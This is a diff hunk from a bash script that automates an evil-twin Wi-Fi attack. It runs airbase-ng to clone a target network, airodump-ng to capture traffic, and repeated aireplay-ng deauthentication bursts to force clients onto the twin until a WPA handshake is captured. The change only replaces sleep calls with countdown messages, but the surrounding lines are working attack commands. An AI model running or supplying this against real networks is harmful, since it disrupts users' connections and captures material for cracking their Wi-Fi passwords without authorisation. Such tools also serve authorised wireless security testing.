@@ -51,19 +51,19 @@ fi
 log "Starting twin AP for '$ESSID' ($BSSID, ch $CHANNEL)..."
 sudo airbase-ng -e "$ESSID" -a "$BSSID" -c "$CHANNEL" -Z "$AIRBASE_ENC" "$MON_IFACE" >/dev/null 2>&1 &
 PIDS+=("$!")
-sleep 3
+countdown 3 "Starting twin AP"
 
 sudo airodump-ng --bssid "$BSSID" --channel "$CHANNEL" \
     --write "$CAP" --output-format pcap "$MON_IFACE" >/dev/null 2>&1 &
 PIDS+=("$!")
-sleep 2
+countdown 2 "Starting capture"
 
 GOT=0
 for ((r=1; r<=CAP_ROUNDS; r++)); do
     log "Round $r/$CAP_ROUNDS — waiting for a device to hit the twin..."
     [[ -n "$DEAUTH_MON" ]] && \
         sudo aireplay-ng --deauth "$DEAUTH_COUNT" -a "$BSSID" "$DEAUTH_MON" >/dev/null 2>&1 || true
-    sleep "$ROUND_SECS"
+    countdown "$ROUND_SECS" "Waiting for a device to join the twin"
     latest="$(ls -t "$CAP"-*.cap 2>/dev/null | head -1 || true)"
     if [[ -n "$latest" ]] && have_handshake "$latest"; then GOT=1; PCAP="$latest"; break; fi
 done
